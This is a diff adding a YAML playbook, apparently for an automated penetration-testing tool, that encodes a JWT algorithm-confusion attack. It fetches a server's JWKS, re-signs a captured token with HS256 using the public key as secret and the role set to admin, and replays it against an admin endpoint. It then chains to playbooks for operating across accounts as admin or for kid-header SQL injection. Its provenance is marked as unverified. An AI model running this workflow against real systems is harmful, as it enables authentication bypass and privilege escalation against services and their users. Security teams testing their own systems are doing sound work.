@@ -1,0 +1,112 @@
+schema_version: "1.1.0"
+id: jwt-alg-confusion
+title: "JWT algorithm confusion (RS256 -> HS256 via public key)"
+summary: >
+  When a server accepts both RS256 and HS256 and picks the algorithm from the
+  token header, an attacker re-signs the token with HS256 using the server's own
+  RSA public key (from its JWKS) as the HMAC secret — which the server then
+  "verifies" with that same public key.
+category: web-appsec
+tags: [jwt, auth, access-control, algorithm-confusion]
+
+target:
+  kind: web
+  base_url_var: TARGET_URL
+
+surface:
+  description: Applies when RS256 tokens are used and the RSA public key (JWKS) is reachable.
+  required_signals:
+    - auth.jwt.present
+    - auth.jwt.header.alg_rs256
+    - auth.jwt.jwks.exposed
+
+variables:
+  - name: TARGET_URL
+    type: uri
+    external: true
+  - name: original_jwt
+    type: token
+    external: true
+    description: A valid RS256 token (captured, or handed off from jwt-alg-none).
+  - name: public_key
+    type: string
+    description: The server's RSA public key (PEM), reconstructed from its JWKS.
+  - name: forged_jwt
+    type: token
+
+workflow_start: fetch-jwks
+steps:
+  - id: fetch-jwks
+    intent: Retrieve the server's JWKS and reconstruct the RSA public key as PEM.
+    impact: read_only
+    payloads:
+      - "GET {{TARGET_URL}}/.well-known/jwks.json"
+    captures:
+      - name: public_key
+        from: response.body.keys[0]
+    success_indicators:
+      - kind: http
+        status: 200
+        match: 'kty|"n"|BEGIN PUBLIC KEY'
+        confidence: high
+    pivots:
+      on_success: [forge-hs256]
+      on_failure: [done-no-key]
+
+  - id: forge-hs256
+    intent: Re-sign the token with HS256 using the PEM public key as the HMAC secret, elevating the role claim.
+    impact: state_changing
+    consumes: [original_jwt, public_key]
+    captures:
+      - name: forged_jwt
+        from: derived
+    payloads:
+      - '{{forged_jwt}} = HS256_sign(payload=mutate(decode({{original_jwt}}).payload, role="admin"), key={{public_key}}, header={"alg":"HS256"})'
+    pivots:
+      on_success: [replay]
+
+  - id: replay
+    intent: Replay the HS256-forged token against an admin-only endpoint.
+    impact: state_changing
+    consumes: [forged_jwt]
+    payloads:
+      - "GET {{TARGET_URL}}/admin   Authorization: Bearer {{forged_jwt}}"
+    success_indicators:
+      - kind: http
+        status: 200
+        match: "admin|dashboard"
+        confidence: high
+        note: 401/403 means the server does not accept HS256 for this key — not vulnerable.
+    pivots:
+      on_success: [done-positive]
+      on_failure: [done-negative]
+      handoffs:
+        - on: success
+          target_playbook: auth-admin-pivot
+          condition: "forged admin token accepted — operate across accounts as admin"
+          pass_vars:
+            forged_jwt: admin_token
+        - on: failure
+          target_playbook: jwt-kid-sqli
+          condition: "algorithm confusion rejected — try kid key-injection"
+          pass_vars:
+            original_jwt: original_jwt
+
+  - id: done-positive
+    intent: Terminal — HS256 confusion accepted; forged admin token works.
+    impact: read_only
+  - id: done-negative
+    intent: Terminal — server rejects HS256 for the RSA key.
+    impact: read_only
+  - id: done-no-key
+    intent: Terminal — JWKS/public key not reachable; cannot run this variant.
+    impact: read_only
+
+verified_against:
+  provenance: authored_unverified
+  date: "2026-12-06"
+  source: "https://portswigger.net/web-security/jwt/algorithm-confusion"
+
+references:
+  - "https://portswigger.net/web-security/jwt/algorithm-confusion"
+  - "CWE-347: Improper Verification of Cryptographic Signature"
